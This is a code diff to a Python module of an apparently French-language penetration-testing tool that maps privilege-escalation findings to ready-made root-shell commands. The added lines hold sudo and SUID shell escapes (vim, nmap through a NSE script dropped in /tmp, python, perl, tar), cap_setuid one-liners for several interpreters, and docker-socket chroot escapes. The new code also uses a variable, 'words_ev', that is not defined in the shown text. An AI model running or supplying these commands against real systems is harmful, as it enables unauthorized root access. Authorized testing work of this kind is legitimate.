@@ -17,6 +17,7 @@ import re
 import shlex
 
 from chocoscan.postexploit import GTFOBINS_REF, section
+from chocoscan.postexploit import _gtfo_key as gtfo_key
 from chocoscan.workspace import State
 
 # ── Signaux lus dans le journal et les shells ────────────────────────────────
@@ -96,7 +97,9 @@ GTFO_SUID = {
 }
 GTFO_SUDO = {
     "find": "sudo {p} . -exec /bin/sh \\; -quit", "env": "sudo {p} /bin/sh",
-    "vim": "sudo {p} -c ':!/bin/sh'", "nmap": "sudo {p} --interactive  # puis !sh",
+    "vim": "sudo {p} -c ':!/bin/sh'",
+    # --interactive a disparu de nmap il y a longtemps : la technique actuelle passe par un script NSE
+    "nmap": "echo 'os.execute(\"/bin/sh\")' > /tmp/x.nse && sudo {p} --script=/tmp/x.nse",
     "python3": "sudo {p} -c 'import os;os.system(\"/bin/sh\")'",
     "python": "sudo {p} -c 'import os;os.system(\"/bin/sh\")'",
     "perl": "sudo {p} -e 'exec \"/bin/sh\";'", "awk": "sudo {p} 'BEGIN {{system(\"/bin/sh\")}}'",
@@ -106,6 +109,16 @@ GTFO_SUDO = {
     "tar": "sudo {p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
 }
 _BIN_IN_TITLE = re.compile(r"\b([A-Za-z][\w.+-]*)\b")
+
+# cap_setuid : la commande dépend du langage du binaire (contrairement à sudo/SUID, le
+# binaire tourne déjà sans sudo ni bit -s, la capability suffit à passer root).
+CAP_SETUID_CMD = {
+    "python3": "{p} -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'",
+    "python": "{p} -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'",
+    "perl": "{p} -e 'use POSIX qw(setuid); POSIX::setuid(0); exec \"/bin/sh\";'",
+    "ruby": "{p} -e 'Process::Sys.setuid(0); exec \"/bin/sh\"'",
+    "php": "{p} -r 'posix_setuid(0); system(\"/bin/sh\");'",
+}
 
 
 def _finding_command(f: dict) -> str:
@@ -117,21 +130,36 @@ def _finding_command(f: dict) -> str:
         return f"ls -l {path}; file {path}; strings {path} | head -n 60"
     if kind == "group" and "docker" in title:
         return "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
+    if kind == "sudo" and re.search(r"(?i)\bALL\b", title):
+        return "sudo su -   # accès sudo complet (ALL) : shell root direct"
     if kind in ("sudo", "suid"):
         table = GTFO_SUDO if kind == "sudo" else GTFO_SUID
-        words = [w for w in _BIN_IN_TITLE.findall(title) if w.lower() in table]
-        if words:
-            bn = words[-1].lower()
-            path = f.get("evidence", "").strip().split()[0] if kind == "suid" and f.get("evidence", "").startswith("/") else bn
-            return table[bn].format(p=path)
+        # sudo sans argument fixé (juste le binaire) : exploitable comme en SUID. Avec un
+        # argument (un script précis), sudoers restreint à CE script : pas de GTFOBins générique.
+        bare = kind == "suid" or len(words_ev) == 1
+        raw_bin, key = "", ""
+        for w in reversed(_BIN_IN_TITLE.findall(title)):
+            # Le titre ne garde que le nom du binaire, parfois versionné (python3.11, vim.basic,
+            # php8.2…) : on essaie le mot tel quel, puis sa forme normalisée (_gtfo_key).
+            k = w.lower() if w.lower() in table else (gtfo_key(w) if bare else "")
+            if k in table:
+                raw_bin, key = w, k
+                break
+        if key:
+            p = (f.get("evidence", "").strip().split()[0] if kind == "suid" and f.get("evidence", "").startswith("/")
+                 else raw_bin)
+            return table[key].format(p=p)
         if kind == "sudo":
             name = path.strip("'").rsplit("/", 1)[-1]
             if path and name not in GTFOBINS_REF:                 # script ou programme maison
                 return f"ls -l {path}; cat {path}"
             return "sudo -l   # puis exploiter l'entrée (voir GTFOBins)"
     if kind == "capability" and "cap_setuid" in title:
-        bn = (_BIN_IN_TITLE.findall(title) or [""])[0]
-        return f"{bn} -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'  # si Python"
+        raw = (_BIN_IN_TITLE.findall(title) or [""])[0]
+        key = gtfo_key(raw) or raw.lower()
+        if key in CAP_SETUID_CMD:
+            return CAP_SETUID_CMD[key].format(p=raw)
+        return f"{raw} ...   # binaire avec cap_setuid : à adapter pour lui faire exécuter un shell"
     if kind == "socket":
         return "docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it alpine chroot /mnt sh"
     if kind == "file":
